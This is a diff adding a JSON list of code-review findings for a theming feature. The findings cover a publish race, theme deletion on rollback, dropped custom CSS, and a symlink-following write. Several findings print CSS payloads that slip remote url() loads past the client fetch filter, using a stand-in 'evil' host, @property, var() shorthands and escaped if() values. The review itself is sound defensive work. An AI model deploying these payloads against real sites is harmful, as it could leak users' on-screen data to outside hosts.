@@ -1,0 +1,259 @@
+[
+  {
+    "candidate": 0,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 249,
+    "title": "Publish accepts color-only themes that the web client drops, so t3_theme_set reports success but no client switches",
+    "body": "publish validates only with environmentThemeFileHasColors: `(file.colors !== undefined && Object.keys(file.colors).length > 0)`. The contract allows any key matching /^[a-zA-Z][a-zA-Z0-9]{0,63}$/ with any non-empty string value. t3_theme_set({themeId: \"x\", theme: {name, appearance: \"dark\", colors: {typo: \"red\"}}}) writes the file, returns {published: true} and sets defaultTheme \"x\". The web client's publishedThemeDefinitions keeps a theme only if it has canvas+accent or if lenientThemeColorOverrides yields a known role with a valid color, so it drops this one. getThemeDefinition(\"x\") is null and adoptDefaultTheme returns at `if (generation === null || definition === null) return;`. The client never switches while the agent was told it succeeded.",
+    "reason": "The new agent publish path reports success for themes no client can resolve"
+  },
+  {
+    "candidate": 1,
+    "verdict": "confirmed",
+    "same_as": 0,
+    "reason": "Same loose environmentThemeFileHasColors check against the client's publishedThemeDefinitions filter; an invalid color value on a known role needs the same fix"
+  },
+  {
+    "candidate": 2,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 260,
+    "title": "Concurrent publishes of the same theme id share one staging file",
+    "body": "`const staging = `${destination}.staging-${process.pid}`;` is the same for every publish of a given id in the process. Write, rename and cleanup each wait on the filesystem, and only refresh is behind refreshSemaphore. With two concurrent t3_theme_set calls for the same id: A writes staging, B overwrites it, A renames it (publishing B's content) and reports success. B's rename then fails with ENOENT, `Effect.tapError(() => fs.remove(staging, ...))` runs, and B reports not-published even though its content is the one served.",
+    "reason": "Shared PID-based staging path with no serialization of concurrent writes"
+  },
+  {
+    "candidate": 3,
+    "verdict": "confirmed",
+    "same_as": 2,
+    "reason": "Same shared staging path race"
+  },
+  {
+    "candidate": 4,
+    "verdict": "confirmed",
+    "same_as": 2,
+    "reason": "Same shared staging path race"
+  },
+  {
+    "candidate": 5,
+    "verdict": "plausible",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 260,
+    "title": "Concurrent same-id publishes in one process share one staging file",
+    "body": "`const staging = `${destination}.staging-${process.pid}`;` is identical for every publish of the same themeId in one server process. The write/rename at lines 261-266 is not under refreshSemaphore or any lock. Two t3_theme_set calls with the same themeId can interleave: A writes, B truncates and rewrites, A renames B's contents into place, and B's rename fails with ENOENT, so B returns not-published even though its content may be live. Overlapping truncating writes can also leave mixed content that the reader rejects. The post-check then removes the destination.",
+    "reason": "The mechanism is real but needs two concurrent publish calls to interleave; a test running two same-id publishes at once would confirm it."
+  },
+  {
+    "candidate": 6,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 262,
+    "title": "MCP publish writes through a symlink at the predictable staging path",
+    "body": "`Effect.andThen(fs.writeFileString(staging, contents))` opens `${destination}.staging-${process.pid}` normally and follows a symlink already there, so the theme JSON overwrites the symlink's target. The CLI publisher in cli/theme.ts:319-330 unlinks the path and opens it with `O_CREAT | O_EXCL` (\"O_EXCL prevents following a symlink at the predictable staging path\"), and cli/theme.test.ts asserts \"never writes through a symlink at the staging path\". The new MCP publish path drops that guard.",
+    "reason": "The PR adds a second writer that breaks a symlink guard the codebase already enforces and tests on the CLI writer."
+  },
+  {
+    "candidate": 7,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 269,
+    "title": "Publish succeeds while pushing later themes past the total-size limit",
+    "body": "readPublishedThemes walks entries in sorted order and `break`s once `totalBytes > MAX_THEME_TOTAL_BYTES` (192 KiB). Publishing a new or larger theme whose id sorts before existing themes can push the running total over the limit, so later themes are no longer served. The post-write check `if (!themes.some((theme) => theme.id === themeId))` only confirms the new id, so the call returns success while previously published themes disappear from clients.",
+    "reason": "The check meant to confirm the result is served ignores collateral loss of other themes, and agents can now trigger it."
+  },
+  {
+    "candidate": 8,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 270,
+    "title": "A failed replacement deletes the previously working theme",
+    "body": "When republishing an existing id with a larger valid file, `fs.rename(staging, destination)` (line 263) first overwrites the old file. If the larger file pushes the sorted directory over MAX_THEME_TOTAL_BYTES before the reader reaches this id, refresh does not return it, and `yield* fs.remove(destination, { force: true })` deletes it. Nothing keeps a backup of the old contents (the CLI keeps a `.rollback-` copy), so the call fails and the old theme is gone.",
+    "reason": "No rollback copy is kept; the cleanup branch deletes the destination, which held the previous theme."
+  },
+  {
+    "candidate": 9,
+    "verdict": "confirmed",
+    "same_as": 8,
+    "reason": "Same defect as #8: replacement renamed over the original, then removed when refresh can't serve it."
+  },
+  {
+    "candidate": 10,
+    "verdict": "confirmed",
+    "file": "apps/server/src/environmentTheme.ts",
+    "line": 270,
+    "title": "Failed theme update deletes the previously published theme",
+    "body": "Trigger: published themes total close to MAX_THEME_TOTAL_BYTES (192 KiB) and an agent calls t3_theme_set to update one of them (same themeId) with a larger file that is still under 32 KiB, so the total passes the limit at that file's place in sorted order. publish renames the staging file over the existing one (`Effect.andThen(fs.rename(staging, destination))`), then refresh skips it because readPublishedThemes stops at `if (totalBytes > MAX_THEME_TOTAL_BYTES) ... break;`. The failure path then runs `yield* fs.remove(destination, { force: true }).pipe(Effect.ignore);`. destination now holds the replacement, so the original theme is deleted for good, and the call only reports \"not-published\". The old theme should have stayed unchanged.",
+    "reason": "The rename overwrites the old file before the check, and the rollback deletes the destination instead of restoring the old file."
+  },
+  {
+    "candidate": 11,
+    "verdict": "confirmed",
+    "same_as": 10,
+    "reason": "Same defect: the rollback after an over-limit update deletes the replaced file."
+  },
+  {
+    "candidate": 12,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "The tool deliberately reads only published themes: the themeId parameter is annotated \"Also return this published theme's file.\" Reading built-in palettes would be a feature, not a fix."
+  },
+  {
+    "candidate": 13,
+    "verdict": "refuted",
+    "same_as": 12,
+    "reason": "Same as 12: a deliberate scope limit, not a defect."
+  },
+  {
+    "candidate": 14,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Needs a rare I/O failure in updateSettings after a successful publish. The agent gets an error and can retry, and publishing again under the same id is safe. Making the two writes all-or-nothing is hardening, not a defect."
+  },
+  {
+    "candidate": 15,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Replace-on-same-id is deliberate: the tool description says \"With `theme`, publish it as `themeId` (the same id updates it)\" and the service doc says \"Writes the theme file under `themeId`, replacing one already there.\" t3_theme_read lists published ids so the agent can see which are taken. The existing CLI publish (apps/server/src/cli/theme.ts) also replaces an existing file; its rollback copy only covers a failed write."
+  },
+  {
+    "candidate": 16,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "The error code is loose, but the message the agent receives names the server-side cause: \"not-published\": \"could not be published. The themes directory may be full or not writable.\" This is a matter of error classification and wording, and the message does not mislead the agent into thinking its input was wrong."
+  },
+  {
+    "candidate": 17,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Pre-existing. The precedence `getCustomThemes().find(...) ?? getEnvironmentThemes().find(...)` in getThemeDefinition (apps/web/src/themePalette.ts:1201-1202) is unchanged by this PR. Before this PR, `t3 theme set ./file.json` could already publish any id and set it as defaultTheme (cli/theme.ts writeDefaultTheme), with the same shadowing on a client that has a local theme with that id. The PR adds another publisher but does not change or worsen the resolution."
+  },
+  {
+    "candidate": 18,
+    "verdict": "refuted",
+    "same_as": 17,
+    "reason": "Same local-theme shadowing as candidate 17."
+  },
+  {
+    "candidate": 19,
+    "verdict": "refuted",
+    "same_as": 17,
+    "reason": "Same local-theme shadowing as candidate 17."
+  },
+  {
+    "candidate": 20,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Documented limitation: docs/user/appearance.md says environment themes and defaults come only from the server serving the app or the desktop's main local environment, and 'other connections do not use them'. The tool says 'switch this machine's web and desktop clients'. `t3 theme set` already behaves this way."
+  },
+  {
+    "candidate": 21,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Deliberate and documented. getThemeDefinition checks custom themes before environment themes, and docs/user/appearance.md says 'A saved custom theme with the same ID takes precedence.'"
+  },
+  {
+    "candidate": 22,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Deliberate, per the comment on the line: '// A merge keeps the target's CSS when this draft has none.' followed by `const cssForSave = css.trim() ? css : (mergeTarget?.css ?? \"\");`. The user can clear the CSS by editing the target theme itself."
+  },
+  {
+    "candidate": 23,
+    "verdict": "confirmed",
+    "file": "apps/web/src/themeCss.ts",
+    "line": 13,
+    "title": "@property initial-value bypasses the client no-remote-load filter",
+    "body": "Trigger: theme CSS such as `@property --leak { syntax: \"*\"; inherits: true; initial-value: url(https://evil/x); } [data-chat-header] { background-image: var(--leak); }`. In imported theme files it works as written, because parseThemeFile only checks length. For agent-published themes, an escaped name like `u\\72l(` gets past the server text check; the server code admits escapes can dodge that check. stripFetches only checks `if (\"style\" in rule && rule.style instanceof CSSStyleDeclaration)` and `if (\"cssRules\" in rule && rule.cssRules instanceof CSSRuleList)`. A CSSPropertyRule has neither (its value is in `initialValue`), so the URL is never removed. The consuming declaration `background-image: var(--leak)` passes themeCssValueFetches because it has no `url(` and no backslash. The browser substitutes the registered initial value and fetches the remote URL, which breaks the stated guarantee that theme CSS cannot load files. Fix: drop CSSPropertyRule (or any non-style rule whose descriptors fetch), or check `initialValue` with themeCssValueFetches.",
+    "reason": "CSSPropertyRule is skipped by stripFetches and var() consumers pass the value check"
+  },
+  {
+    "candidate": 24,
+    "verdict": "confirmed",
+    "same_as": 23,
+    "reason": "Same @property initial-value bypass as candidate 23"
+  },
+  {
+    "candidate": 25,
+    "verdict": "confirmed",
+    "file": "apps/web/src/themeCss.ts",
+    "line": 13,
+    "title": "@property initial-value url() bypasses the theme CSS fetch filter",
+    "body": "Trigger: an imported or saved theme whose CSS contains `@property --p { syntax: \"*\"; inherits: true; initial-value: url(https://evil/x); } input[value^=a] { background-image: var(--p); }`. stripFetches only inspects rules with a style declaration list or nested rules: `if (\"style\" in rule && rule.style instanceof CSSStyleDeclaration)` and `if (\"cssRules\" in rule && rule.cssRules instanceof CSSRuleList)`. An @property rule has neither, so its initialValue is never checked. The declaration `background-image: var(--p)` passes themeCssValueFetches: it contains var( but no backslash, so `if (unparsed && value.includes(\"\\\\\")) return true;` does not fire, and it has no url(. When the style is computed the browser substitutes the registered initial value and loads the remote image. This breaks the stated guarantee that theme CSS cannot load remote files. The server's text check only runs for agent publishes, not for imported or locally saved themes.",
+    "reason": "CSSPropertyRule descriptors are never inspected by stripFetches"
+  },
+  {
+    "candidate": 26,
+    "verdict": "confirmed",
+    "same_as": 25,
+    "file": "apps/web/src/themeCss.ts",
+    "line": 13,
+    "title": "@property initial-value url() bypasses the theme CSS fetch filter",
+    "body": "Same defect as candidate 25: the CSSPropertyRule initial-value descriptor is not inspected.",
+    "reason": "duplicate of 25"
+  },
+  {
+    "candidate": 27,
+    "verdict": "confirmed",
+    "file": "apps/web/src/themeCss.ts",
+    "line": 17,
+    "title": "Shorthand that mixes var() and a remote url() passes the filter",
+    "body": "Trigger: theme CSS such as `input[value^=a] { background: var(--x, ) url(https://evil/a.png); }`. A shorthand containing var() is stored as longhands whose values are pending substitution. The stylesheet API lists only the longhands (`const property = style.item(index);`) and getPropertyValue returns an empty string for each one, so `themeCssValueFetches(property, style.getPropertyValue(property))` is called with '' and returns false. Nothing is removed. At computed-style time the var() is substituted and the remote url() loads, which can leak on-screen attribute values to another host. The same applies to list-style, mask, border-image and -webkit-mask. Imported, saved and environment-file themes get no server text check.",
+    "reason": "Longhands of a var() shorthand read as an empty string, so the url() is never seen"
+  },
+  {
+    "candidate": 28,
+    "verdict": "refuted",
+    "reason": "The web app already requires browsers that support constructable stylesheets: it depends on Tailwind v4 (apps/web/package.json: \"tailwindcss\": \"^4.0.0\"), which needs Safari 16.4 or later, the same version that added constructable stylesheets. Desktop runs on Electron (Chromium). Safari versions before 16.4 are not a supported target."
+  },
+  {
+    "candidate": 29,
+    "verdict": "refuted",
+    "reason": "This is about how strict a test check is, which is a test convention, not a product defect. The attribute is currently set from the message role: `data-message-role={row.kind === \"message\" ? row.message.role : undefined}` in MessagesTimeline.tsx:1631."
+  },
+  {
+    "candidate": 30,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Concerns how strict the hook-presence test's regex is (test harness strictness). The `\\b` pattern does accept longer prefixed names, but that is test-convention looseness, not a product defect."
+  },
+  {
+    "candidate": 31,
+    "verdict": "confirmed",
+    "file": "apps/web/src/components/settings/ThemeImportDialog.tsx",
+    "line": 334,
+    "title": "Importing a conflicting theme as a copy silently drops its custom CSS",
+    "body": "Trigger: import a theme file that has `css` and an id that already exists, then choose 'copy'. resolveConflicts calls `installCustomTheme(versionedCopy(theme, preferredName))`, and versionedCopy rebuilds the theme via `parseThemeFile({ version, name, appearance: theme.appearance, colors: theme.colors, ...(theme.variants ? {...} : {}), ...(theme.managed ? { managed: true } : {}) })` (lines 334-341 and 345-352) without `css`. The installed copy has no custom CSS even though this PR makes css part of the theme file and says it is included in exports.",
+    "reason": "versionedCopy omits css when it rebuilds the theme"
+  },
+  {
+    "candidate": 31,
+    "verdict": "confirmed",
+    "file": "apps/web/src/vscodeThemeImport.ts",
+    "line": 444,
+    "title": "Batch import renaming/pairing rebuilds themes without css",
+    "body": "Trigger: drop several T3 theme files with css at once. installThemeBatch runs `pairVsCodeThemes(resolveThemeLabelCollisions(parsed))`. When two files share an id, resolveThemeLabelCollisions' `rename` calls `parseThemeFile({ version, name, appearance, colors, variants?, managed? })` with no css. When labels like 'X Light'/'X Dark' pair, pairVsCodeThemes calls `parseThemeFile({ ..., name: key, appearance: 'light', colors: group.light[0]!.colors, variants: { dark: group.dark[0]!.colors } })` with no css. The installed themes lose their custom CSS.",
+    "reason": "rename/pair reconstruct themes without css"
+  },
+  {
+    "candidate": 32,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Clients ignore unresolvable ids (useDefaultTheme.ts: `if (!input.resolves) return null;`). Setting it needs settings-write scope, an admin who could already switch the theme via the CLI or MCP. The stale comment is documentation."
+  },
+  {
+    "candidate": 33,
+    "verdict": "confirmed",
+    "file": "packages/shared/src/themeCss.ts",
+    "line": 6,
+    "title": "Escaped url() inside if() or a custom --function() bypasses the client fetch filter",
+    "body": "Trigger: theme CSS `[data-x] { background-image: if(style(--a: 1): u\\72l(https://evil/a); else: none) }` (or `--f(u\\72l(...))` with an @function). Values with arbitrary substitution functions stay unparsed, so getPropertyValue returns the raw text with the escape. themeCssValueFetches only rejects escapes when `property.startsWith(\"--\") || UNPARSED_VALUE.test(value)` with `const UNPARSED_VALUE = /var\\(|env\\(|attr\\(/i;`. `if(` and `--f(` are not listed, and `u\\72l(` does not match URL_NOT_LOCAL or FETCHES_BY_STRING, so stripFetches keeps the declaration. At compute time the escape tokenizes to url() and the browser fetches the remote URL. The desktop app pins Electron 44 (Chromium with if() and @function). The server check is text-only and documented as bypassable by escapes, so this client check is the only guard.",
+    "reason": "UNPARSED_VALUE omits if() and dashed custom functions, which keep escapes the same way var() does"
+  },
+  {
+    "candidate": 34,
+    "verdict": "refuted",
+    "same_as": null,
+    "reason": "Comment-only inaccuracy (names themeCss.test.ts instead of themeCssHooks.test.ts). No behavior is affected."
+  }
+]
